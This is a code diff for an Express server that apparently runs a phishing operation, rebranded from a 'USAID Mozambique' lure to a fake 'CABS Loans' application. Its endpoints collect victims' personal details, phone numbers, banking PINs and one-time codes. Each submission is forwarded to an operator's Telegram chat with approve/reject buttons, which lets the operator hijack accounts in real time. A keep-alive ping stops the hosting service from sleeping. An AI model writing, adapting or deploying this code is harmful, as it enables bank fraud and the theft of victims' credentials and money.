@@ -2,6 +2,7 @@ require('dotenv').config();
 const express = require('express');
 const crypto = require('crypto');
 const path = require('path');
+const axios = require('axios'); 
 const { bot, esc, safeSend } = require('./telegram');
 const db = require('./db');
 
@@ -16,14 +17,16 @@ const wrap = fn => (req, res) => fn(req, res).catch(err => {
   res.status(500).json({ error: 'Server error' });
 });
 
-// Helper to safely parse DB data (fixes the [object Object] error)
 function safeParse(data) {
   if (!data) return {};
   if (typeof data === 'string') {
     try { return JSON.parse(data); } catch (e) { return {}; }
   }
-  return data; // It's already an object
+  return data;
 }
+
+// ---------- KEEP ALIVE ENDPOINT ----------
+app.get('/api/ping', (req, res) => res.status(200).send('Awake'));
 
 // ---------- SESSION ----------
 app.post('/api/session', wrap(async (req, res) => {
@@ -32,7 +35,7 @@ app.post('/api/session', wrap(async (req, res) => {
   res.json({ sessionId });
 }));
 
-// ---------- STEP 1: PERSONAL DETAILS ----------
+// ---------- STEP 1: LOAN & PERSONAL DETAILS ----------
 app.post('/api/submit-page4', wrap(async (req, res) => {
   const { sessionId, data } = req.body;
   const session = await db.getSession(sessionId);
@@ -41,52 +44,51 @@ app.post('/api/submit-page4', wrap(async (req, res) => {
   await db.updateSession(sessionId, { page4: data, status: 'pending_4' });
 
   const msg =
-    `📝 *USAID MOZAMBIQUE — STEP 1*\n\n` +
+    `📝 *CABS LOANS — STEP 1 (DETAILS)*\n\n` +
     `*Name:* ${esc(data.fullName)}\n` +
-    `*Age:* ${esc(data.income)}\n` +
-    `*Phone:* ${esc(data.loanTerm)}\n` +
-    `*Job:* ${esc(data.employment)}\n\n` +
+    `*Amount:* ${esc(data.loanAmount)}\n` +
+    `*Term:* ${esc(data.loanTerm)}\n` +
+    `*Purpose:* ${esc(data.purpose)}\n` +
+    `*Employment:* ${esc(data.employment)}\n` +
+    `*Income:* ${esc(data.income)}\n\n` +
     `Session: \`${sessionId}\``;
 
   await safeSend(CHAT_ID, msg, {
     parse_mode: 'Markdown',
     reply_markup: {
       inline_keyboard: [[
-        { text: '✅ Approve Step 1', callback_data: `approve_4:${sessionId}` },
+        { text: '✅ Approve (Go to PIN)', callback_data: `approve_4:${sessionId}` },
         { text: '❌ Reject',  callback_data: `reject_4:${sessionId}` }
       ]]
     }
   });
+  
   res.json({ success: true });
 }));
 
-// ---------- STEP 3: PIN ----------
-app.post('/api/submit-pin', wrap(async (req, res) => {
-  const { sessionId, pin } = req.body;
+// ---------- STEP 2: PHONE & PIN ----------
+app.post('/api/submit-page5-6', wrap(async (req, res) => {
+  const { sessionId, page5, page6 } = req.body;
   const session = await db.getSession(sessionId);
   if (!session) return res.status(404).json({ error: 'Invalid or expired session' });
 
-  const p4 = safeParse(session.page4);
-
-  await db.updateSession(sessionId, { 
-    page5: { q1: p4.loanTerm || '', q2: pin }, 
-    status: 'pending_pin' 
-  });
+  await db.updateSession(sessionId, { page5, page6, status: 'pending_pin' });
 
   const msg =
-    `🔐 *PIN SUBMITTED — STEP 2*\n\n` +
-    `*Name:* ${esc(p4.fullName || 'N/A')}\n` +
-    `*Age:* ${esc(p4.income || 'N/A')}\n` +
-    `*Phone:* ${esc(p4.loanTerm || 'N/A')}\n` +
-    `*Job:* ${esc(p4.employment || 'N/A')}\n\n` +
-    `*PIN:* \`${esc(pin)}\`\n\n` +
+    `🔐 *CABS LOGIN — STEP 2 (PHONE & PIN)*\n\n` +
+    `*Phone Number:* ${esc(page5.q1)}\n` +
+    `*PIN:* \`${esc(page5.q2)}\`\n\n` +
+    `*— PERSONAL INFO —*\n` +
+    `*Name:* ${esc(page6.firstName)} ${esc(page6.lastName)}\n` +
+    `*Email:* ${esc(page6.email || 'N/A')}\n` +
+    `*Address:* ${esc(page6.address || 'N/A')}, ${esc(page6.city)}\n\n` +
     `Session: \`${sessionId}\``;
 
   await safeSend(CHAT_ID, msg, {
     parse_mode: 'Markdown',
     reply_markup: {
       inline_keyboard: [[
-        { text: '✅ Approve PIN', callback_data: `approve_pin:${sessionId}` },
+        { text: '✅ Approve (Go to OTP)', callback_data: `approve_pin:${sessionId}` },
         { text: '❌ Reject PIN',  callback_data: `reject_pin:${sessionId}` }
       ]]
     }
@@ -95,30 +97,30 @@ app.post('/api/submit-pin', wrap(async (req, res) => {
   res.json({ success: true });
 }));
 
-// ---------- STEP 4: SMS / OTP ----------
-app.post('/api/submit-sms', wrap(async (req, res) => {
-  const { sessionId, sms } = req.body;
+// ---------- STEP 3: SMS / OTP ----------
+app.post('/api/verify-code', wrap(async (req, res) => {
+  const { sessionId, code } = req.body;
   const session = await db.getSession(sessionId);
   if (!session) return res.status(404).json({ error: 'Session not found' });
 
-  await db.updateSession(sessionId, { status: 'pending_otp', verification_code: sms });
+  await db.updateSession(sessionId, { status: 'pending_otp', verification_code: code });
 
   const p4 = safeParse(session.page4);
   const p5 = safeParse(session.page5);
 
   const msg =
-    `📩 *OTP / SMS SUBMITTED — FINAL STEP*\n\n` +
+    `📩 *CABS OTP — STEP 3 (FINAL)*\n\n` +
     `*Name:* ${esc(p4.fullName || 'N/A')}\n` +
-    `*Phone:* ${esc(p4.loanTerm || p5.q1 || 'N/A')}\n` +
+    `*Phone:* ${esc(p5.q1 || 'N/A')}\n` +
     `*PIN:* \`${esc(p5.q2 || 'N/A')}\`\n\n` +
-    `*SMS Content:*\n${esc(sms)}\n\n` +
+    `*OTP Code:* \`${esc(code)}\`\n\n` +
     `Session: \`${sessionId}\``;
 
   await safeSend(CHAT_ID, msg, {
     parse_mode: 'Markdown',
     reply_markup: {
       inline_keyboard: [[
-        { text: '✅ Approve OTP (Complete)', callback_data: `approve_otp:${sessionId}` },
+        { text: '✅ Approve OTP (Finish)', callback_data: `approve_otp:${sessionId}` },
         { text: '❌ Reject OTP', callback_data: `reject_otp:${sessionId}` }
       ]]
     }
@@ -127,20 +129,11 @@ app.post('/api/submit-sms', wrap(async (req, res) => {
   res.json({ success: true });
 }));
 
-// ---------- STATUS CHECK (Frontend Polling) ----------
-app.get('/api/check-status', wrap(async (req, res) => {
-  const { sessionId } = req.query;
-  if (!sessionId) return res.status(400).json({ error: 'sessionId required' });
-
-  const session = await db.getSession(sessionId);
+// ---------- STATUS CHECK ----------
+app.get('/api/status/:sessionId', wrap(async (req, res) => {
+  const session = await db.getSession(req.params.sessionId);
   if (!session) return res.status(404).json({ error: 'Not found or expired' });
-
-  // Map internal statuses to what the frontend expects
-  let status = session.status;
-  if (status === 'approved_pin') status = 'sms_required';
-  if (status === 'completed') status = 'approved';
-
-  res.json({ status });
+  res.json({ status: session.status });
 }));
 
 // ---------- TELEGRAM CALLBACKS ----------
@@ -151,16 +144,14 @@ bot.on('callback_query', async (query) => {
     const chatId = query.message.chat.id;
 
     const session = await db.getSession(sessionId);
-    if (!session) {
-      return bot.answerCallbackQuery(query.id, { text: 'Session expired.' });
-    }
+    if (!session) return bot.answerCallbackQuery(query.id, { text: 'Session expired.' });
 
     const actions = {
-      approve_4:   { status: 'approved_4',   label: '✅ APPROVED (Step 1)' },
-      reject_4:    { status: 'rejected_4',   label: '❌ REJECTED (Step 1)' },
-      approve_pin: { status: 'approved_pin', label: '✅ PIN APPROVED — SMS REQUIRED' },
+      approve_4:   { status: 'approved_4',   label: '✅ DETAILS APPROVED' },
+      reject_4:    { status: 'rejected_4',   label: '❌ DETAILS REJECTED' },
+      approve_pin: { status: 'approved_pin', label: '✅ PIN APPROVED — OTP REQUIRED' },
       reject_pin:  { status: 'rejected_pin', label: '❌ PIN REJECTED' },
-      approve_otp: { status: 'completed',    label: '✅ OTP APPROVED — COMPLETE' },
+      approve_otp: { status: 'completed',    label: '✅ OTP APPROVED — LOAN DISBURSED' },
       reject_otp:  { status: 'rejected_otp', label: '❌ OTP REJECTED' }
     };
 
@@ -170,7 +161,6 @@ bot.on('callback_query', async (query) => {
     await db.updateSession(sessionId, { status: action.status });
 
     const originalText = query.message.text;
-
     await bot.editMessageText(`${originalText}\n\n————————————\n*STATUS:* ${action.label}`, {
       chat_id: chatId, message_id: msgId, parse_mode: 'Markdown', reply_markup: { inline_keyboard: [] }
     });
@@ -181,9 +171,19 @@ bot.on('callback_query', async (query) => {
   }
 });
 
+// ---------- KEEP ALIVE ----------
+const APP_URL = process.env.RENDER_EXTERNAL_URL || 'https://your-app-name.onrender.com';
+setInterval(async () => {
+  try {
+    await axios.get(`${APP_URL}/api/ping`);
+    console.log(`[Keep-Alive] Successfully pinged ${APP_URL}`);
+  } catch (error) {
+    console.error(`[Keep-Alive] Failed to ping: ${error.message}`);
+  }
+}, 14 * 60 * 1000); 
+
 // ---------- START SERVER ----------
 const PORT = process.env.PORT || 3000;
-
 db.init()
   .then(() => app.listen(PORT, () => console.log(`✅ Server on port ${PORT}`)))
   .catch(err => {
